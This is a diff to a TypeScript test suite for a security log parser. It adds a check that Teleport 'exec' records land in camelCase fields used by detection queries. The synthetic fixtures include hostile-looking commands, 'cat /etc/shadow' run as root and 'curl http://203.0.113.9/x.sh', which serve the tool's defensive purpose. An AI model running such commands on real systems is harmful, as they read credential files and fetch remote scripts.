@@ -4718,7 +4718,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 474;    // may only grow
+  const FIXED_FLOOR = 475;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -11849,6 +11849,64 @@ const covered = new Set<string>();
     ok(re.test("malware") && re.test("edr"),
       `3ek: …without losing the buckets it already matched`);
   }
+}
+
+// ── 3el. One concept, one key ───────────────────────────────────────────────
+// The same question 3ek asks of `category`, asked of the `fields` map: 166 of
+// the 180 keys the corpus produces are camelCase, and `commandLine` and
+// `targetUser` are canonical homes named across this tree. Teleport wrote both
+// in snake_case, so its records were the ones nothing reading those keys saw.
+{
+  const fkDir = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+  const fkLines: string[] = [];
+  for (const f of fs.readdirSync(fkDir)) {
+    if (!f.endsWith(".json")) continue;
+    let j: any; try { j = JSON.parse(fs.readFileSync(path.join(fkDir, f), "utf8")); } catch { continue; }
+    for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+      const l = typeof c === "string" ? c : c?.line;
+      if (typeof l === "string" && l.trim()) fkLines.push(l);
+    }
+  }
+  const keys = new Map<string, Set<string>>();
+  for (const line of fkLines) {
+    let r: any; try { r = parseLogLine(line); } catch { continue; }
+    const fl = r?.fields;
+    if (!fl || typeof fl !== "object") continue;
+    for (const k of Object.keys(fl)) {
+      const folded = k.toLowerCase().replace(/[_-]/g, "");
+      if (!keys.has(folded)) keys.set(folded, new Set());
+      keys.get(folded)!.add(k);
+    }
+  }
+  const split = [...keys].filter(([, spellings]) => spellings.size > 1);
+  ok(split.length === 0,
+    `3el: no concept is split across two fields.* key spellings `
+    + `(${split.slice(0, 4).map(([f, s]) => `${f}: ${[...s].join(" / ")}`).join("; ")})`);
+  ok(keys.size > 150, `3el: …and the field vocabulary is intact (${keys.size} keys)`);
+
+  // The two that were split, by name, so the regression is legible. Teleport is
+  // a bastion: `exec` is a command run THROUGH it, as a login that is usually
+  // not the operator's own — the shape a credential-access query looks for.
+  const tp: any = parseLogLine(JSON.stringify({
+    event: "exec", uid: "u9", code: "T3002I", user: "mallory", login: "root",
+    server_hostname: "prod-db-01", "addr.remote": "203.0.113.9:52000",
+    command: "cat /etc/shadow", exitCode: 0,
+  }));
+  ok(String(tp?.parserUsed) === "teleport", `3el: the Teleport exec record parses (got ${tp?.parserUsed})`);
+  ok(tp?.fields?.commandLine === "cat /etc/shadow",
+    `3el: the command reaches commandLine, the key every LOLBin query reads (got ${JSON.stringify(tp?.fields)})`);
+  ok(tp?.fields?.targetUser === "root",
+    `3el: …and the login it ran as reaches targetUser (got ${JSON.stringify(tp?.fields?.targetUser)})`);
+  ok(tp?.fields?.command_line === undefined && tp?.fields?.target_user === undefined,
+    `3el: …and the snake_case spellings are gone (got ${JSON.stringify(Object.keys(tp?.fields ?? {}))})`);
+  // The third key of the same trio, which no corpus record exercises: Teleport
+  // names the binary in `program`.
+  const tpProg: any = parseLogLine(JSON.stringify({
+    event: "exec", code: "T3002I", user: "mallory", login: "root",
+    program: "/usr/bin/curl", "addr.remote": "203.0.113.9:52000", command: "curl http://203.0.113.9/x.sh",
+  }));
+  ok(tpProg?.fields?.processName === "/usr/bin/curl",
+    `3el: the program reaches processName (got ${JSON.stringify(tpProg?.fields)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
